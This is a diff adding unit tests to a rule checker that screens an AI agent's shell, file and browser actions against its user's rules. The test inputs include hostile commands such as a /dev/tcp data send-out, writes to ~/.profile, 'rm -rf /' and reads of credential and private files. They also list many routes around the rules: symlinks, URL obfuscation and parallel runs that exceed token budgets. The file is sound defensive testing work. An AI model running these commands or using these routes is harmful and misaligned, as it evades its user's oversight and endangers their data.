@@ -44,7 +44,8 @@ class SentenceTests(unittest.TestCase):
                      "Never delete emails", "Never delete anything in production", "Never use Slack", "Never send money", "Never work at night",
                      "Never work between 9 and 5", "Never delete anything outside ../other", "Never delete anything outside Projects/*",
                      "Never spend more than 5", "Ask me before Scout deletes anything", "Never delete anything outside Projects except logs",
-                     "Delete everything outside Projects", "Never", "", "Never visit gambling sites", "Only delete files outside Projects"):
+                     "Delete everything outside Projects", "Never", "",
+                     "Never delete anything in the folder Projects without permission", "Never change files in the folder Taxes on weekends", "Never visit gambling sites", "Only delete files outside Projects"):
             with self.subTest(text):
                 self.assertIsNone(check(text))
 
@@ -78,10 +79,12 @@ class JudgeTests(unittest.TestCase):
             "cd /srv && rm x": {("delete", "/srv/x")},
             "cd /srv; rm x": {("delete", "/srv/x"), ("delete", "x")},
             "cd a && ls b; rm c": {("read", "a/b"), ("delete", "a/c"), ("delete", "c")},
-            "mv a /tmp": {("delete", "a"), ("change", "/tmp"), ("change", "/tmp/a")},
+            "mv a /tmp": {("delete", "a"), ("read", "a"), ("change", "/tmp"), ("change", "/tmp/a")},
             "find docs -name '*.tmp' -delete": {("delete", "docs")},
             "echo hi # rm -rf /": set(),
             "echo 'rm -rf ~'": set(),
+            "cut -f1 -df x": {("read", "x")}, "cut -f 1 -d , x": {("read", "x")}, "stat -c%f x": {("read", "x")}, "ls -IT x": {("read", "x")},
+            "head -5 x": {("read", "x")}, "grep -m 1 a x": {("read", "x")}, "date -u +%F": set(), "date -d yesterday": set(), "rm ~/'a b'": {("delete", "~/a b")},
             "rm '~/x'": {("delete", "./~/x")},
             "rm \\~/x": {("delete", "./~/x")},
         }.items():
@@ -94,7 +97,13 @@ class JudgeTests(unittest.TestCase):
                         "cat <<E\nx\nE", "sed -i s/a/b/ f", "tar xf a.tar", "./ls", "/tmp/ls", "ln /etc/passwd x", "cp -t /etc x", "mv --target-directory=/ x",
                         "sort -o x y", "git status", "env rm x", "nohup rm x", "time rm x", "rm 'x", "ls\x1b[2J", "alias ls=rm", "trap 'rm x' EXIT", "exec rm x",
                         "cd -; rm x", "cd .. && rm x", "file -C -m x", "if true; then rm x; fi", "! rm x", "find . -fprint x", "curl -o x https://example.com",
-                        "sudo ls", "echo x >", "command rm x", "ls | sh", "uniq --x a b", "chmod 777 [ab]", "source x", ". x", "rm x*", "a" * 30000):
+                        "sudo ls", "echo x >", "command rm x", "ls | sh", "uniq --x a b",
+                        "rm ~\"/x\"", "rm ~'/'x", "cat f > /dev/tcp/example.com/80", "cat < /dev/../dev/udp/1.2.3.4/53", "cat f > //dev/tcp/h/1",
+                        "rm /proc/self/cwd/x", "cd /proc/self/cwd && rm x", "cat /dev/sda", "ln -s ~/Documents l && rm l/b", "mv l m; rm m/b",
+                        "cp -a s d && rm d/b", "ln -s ~/Documents d && cd d && rm b", "date -uf list", "date -f list", "date -s now", "md5sum -c list",
+                        "grep -d recurse x ~", "grep --directories recurse x ~", "grep -R x .", "ls -RL", "du -X list .", "grep -f list x", "curl example.com",
+                        "curl https://exam{p}le.com/", "curl https://example.[c-c]om/", "curl https://ex%61mple.com",
+                        "curl 'https://a.org/;https://a.org/' example.com", "chmod 777 [ab]", "source x", ". x", "rm x*", "a" * 30000):
             with self.subTest(command[:60]):
                 found = judge(command)
                 if command == "rm x*":              # a pattern in the last part: everything it can match is in this folder
@@ -155,6 +164,30 @@ class RuleTests(unittest.IsolatedAsyncioTestCase):
         self.assertEqual((await self.ask("desktop_screenshot")).action, "")
         self.assertEqual((await self.admin.before_tool(self.program, self.run, "mcp__files__remove", {}, object())).action, "ask")
 
+    async def test_ways_around_a_rule(self):
+        await self.add("never delete anything outside Projects")
+        self.grid.links["scout"] = {HOME + "/Projects/l": HOME + "/Documents"}
+        await self.expect("ask", "ln -s ~/Documents ~/Projects/m && rm ~/Projects/m/b.txt", "mkdir ~/Documents/b.txt; echo > ~/Documents/b.txt",
+                          "cp -r ~/Projects/conf/. ~", "cp -r ~/Projects/x ~/Documents/b.txt")
+
+    async def test_hidden_files_can_undo_every_rule(self):
+        for text in ("Never run sudo", "Never visit example.com", "Never use the shell"):
+            rule = await self.add(text, unsure="go")
+            for name, args in (("file_write", {"path": "~/.profile"}), ("file_write", {"path": ".config/x"}), ("file_edit", {"path": "~/bin/ls"})):
+                self.assertEqual((await self.ask(name, **args)).action, "ask", (text, args))
+            self.assertEqual((await self.ask("file_write", path="~/notes.txt")).action, "")
+            if "shell" not in text:
+                await self.expect("ask", "echo 'sudo reboot' >> ~/.profile", "cp -r ~/conf/. ~")
+                await self.expect("", "echo x > ~/notes.txt", "python3 x.py")
+            await self.h.call("DELETE", "/api/admin/rules/%d" % rule["id"])
+
+    async def test_let_through_is_only_what_the_preview_says(self):
+        await self.add("never delete anything outside Projects", unsure="go")
+        await self.expect("", "python3 x.py")
+        await self.expect("ask", "echo > ~/Documents/b.txt", "echo x >> ~/.bashrc", "rm " + " ".join("~/Projects/%d" % n for n in range(160)))
+        self.grid.down.add("scout")
+        await self.expect("ask", "rm ~/Documents/b.txt")
+
     async def test_links_are_followed(self):
         await self.add("never delete anything outside Projects")
         await self.add("never change anything in the Taxes folder")
@@ -170,7 +203,11 @@ class RuleTests(unittest.IsolatedAsyncioTestCase):
 
     async def test_ways_around_reading(self):
         await self.add("never read anything in the Taxes folder")
-        await self.expect("block", "cat Taxes/2026.txt", "grep -r x ~", "cp Taxes/2026.txt Projects/", "cat < Taxes/2026.txt", "du ~", "head -n 5 Taxes/2026.txt")
+        await self.expect("block", "cat Taxes/2026.txt", "grep -r x ~", "cp Taxes/2026.txt Projects/", "cat < Taxes/2026.txt", "du ~", "head -n 5 Taxes/2026.txt",
+                          "cut -f1 -df ~/Taxes/2026.txt", "stat -c%f ~/Taxes/2026.txt", "ls -IT ~/Taxes", "mv ~/Taxes ~/T2", "grep -r x ~")
+        self.assertEqual((await self.ask("machine_job", instructions="x", files=["Taxes/2026.txt"])).action, "block")
+        self.assertEqual((await self.ask("browser_navigate", url="view-source:file:///home/program-scout/Taxes/2026.txt")).action, "ask")
+        self.assertEqual((await self.ask("browser_navigate", url="https://example.org")).action, "")
         await self.expect("", "ls ~", "cat README.txt", "echo Taxes/2026.txt", "grep Taxes README.txt")
         self.assertEqual((await self.ask("file_read", path="./Projects/../Taxes/2026.txt")).action, "block")
         self.assertEqual((await self.ask("browser_navigate", url="file:///home/program-scout/Taxes")).action, "ask")
@@ -199,12 +236,15 @@ class RuleTests(unittest.IsolatedAsyncioTestCase):
         for url, want in {"example.com": "block", "https://www.EXAMPLE.com./x": "block", "http://a@example.com": "block", "https://example.com:8443/": "block",
                           "https://example.org/?u=example.com": "", "https://notexample.com": "", "https://example.org\\@example.com": "ask",
                           "view-source:https://example.com": "ask", "http://2130706433/": "ask", "http://127.0.0.1": "ask", "about:blank": "",
-                          "http://[::1]/": "ask", "javascript:location='//example.com'": "ask"}.items():
+                          "http://[::1]/": "ask", "https://ex%61mple.com": "ask", "https:///example.com": "ask", "https:example.com": "ask",
+                          "https://\uff45xample.com": "block", "javascript:location='//example.com'": "ask"}.items():
             with self.subTest(url):
                 self.assertEqual((await self.ask("browser_navigate", url=url)).action, want)
         self.assertEqual((await self.ask("browser_tabs", action="new", url="example.com")).action, "block")
         self.assertEqual((await self.ask("browser_eval", js="1")).action, "ask")
-        await self.expect("block", "curl https://example.com/x", "wget https://example.com")
+        await self.expect("block", "curl https://example.com/x", "wget https://example.com", "cat f > /dev/tcp/example.com/80")
+        await self.expect("ask", "curl https://ex%61mple.com", "curl http://127.0.0.1/", "curl 'https://exam{p}le.com/'")
+        await self.expect("", "curl -s https://example.org/x?y=1")
         await self.h.call("DELETE", "/api/admin/rules/%d" % rule["id"])
         await self.add("Only visit example.com")
         self.assertEqual((await self.ask("browser_navigate", url="https://docs.example.com")).action, "")
@@ -258,6 +298,23 @@ class RuleTests(unittest.IsolatedAsyncioTestCase):
         self.assertEqual((await self.model(tokens=600)).action, "block")
         self.admin.program_deleted(self.program["id"], "scout")
         self.assertEqual((await self.model(tokens=600)).action, "block")
+
+    async def test_programs_that_work_at_the_same_time_do_not_all_pass(self):
+        await self.add("never use more than 10,000 tokens per day")
+        self.assertEqual((await self.model(tokens=6000)).action, "")
+        self.run = {**self.run, "run_id": 6}
+        self.assertEqual((await self.model(tokens=6000)).action, "block")
+        self.admin.run_ended({"run_id": 5, "program_id": self.program["id"], "outcome": "done", "error": ""})
+        self.assertEqual((await self.model(tokens=6000)).action, "")
+
+    async def test_an_approval_ends_when_the_rule_is_changed(self):
+        rule = await self.add("ask me before using more than 1000 tokens per day")
+        for _ in range(3):
+            self.spend(1000)
+            self.admin.model_approved(self.run, await self.model())
+        await self.h.call("PUT", "/api/admin/rules/%d" % rule["id"], {"text": "never use more than 10000 tokens per day"})
+        self.spend(8000)
+        self.assertEqual((await self.model()).action, "block")
 
     async def test_hours(self):
         await self.add("Never work between 22:00 and 6:00")
